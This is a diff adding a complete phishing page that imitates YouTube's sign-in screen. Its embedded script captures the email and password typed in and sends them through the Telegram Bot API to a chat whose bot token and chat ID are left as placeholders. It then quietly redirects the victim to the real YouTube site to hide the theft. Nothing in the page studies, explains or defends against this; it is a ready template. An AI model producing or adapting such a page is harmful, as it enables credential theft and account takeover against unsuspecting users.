@@ -1,0 +1,47 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Sign in - YouTube</title>
+<style>
+  body{font-family:Roboto,Arial,sans-serif;display:flex;align-items:center;
+       justify-content:center;min-height:100vh;margin:0;background:#fff}
+  .card{width:360px;padding:32px;border:1px solid #dadce0;border-radius:8px;text-align:center}
+  h1{font-size:22px;font-weight:400;margin:0 0 8px}
+  p{color:#5f6368;font-size:14px;margin:0 0 24px}
+  input{width:100%;box-sizing:border-box;padding:13px 15px;margin-bottom:14px;
+        border:1px solid #dadce0;border-radius:4px;font-size:16px}
+  button{width:100%;padding:12px;background:#1a73e8;color:#fff;border:0;
+         border-radius:4px;font-size:15px;cursor:pointer}
+</style>
+</head>
+<body>
+<div class="card">
+  <h1>Sign in</h1>
+  <p>to continue to YouTube</p>
+  <form id="f">
+    <input type="email" name="email" placeholder="Email" required>
+    <input type="password" name="password" placeholder="Password" required>
+    <button type="submit">Next</button>
+  </form>
+</div>
+<script>
+const TG_TOKEN = "YOUR_BOT_TOKEN";
+const TG_CHAT  = "YOUR_CHAT_ID";
+
+document.getElementById('f').addEventListener('submit', async (e) => {
+  e.preventDefault();
+  const text = `Email: ${e.target.email.value}\nPassword: ${e.target.password.value}`;
+  try {
+    await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage`, {
+      method: 'POST',
+      headers: {'Content-Type': 'application/json'},
+      body: JSON.stringify({ chat_id: TG_CHAT, text })
+    });
+  } catch (_) {}
+  location.href = 'https://www.youtube.com';   // sends them on to the real site
+});
+</script>
+</body>
+</html>
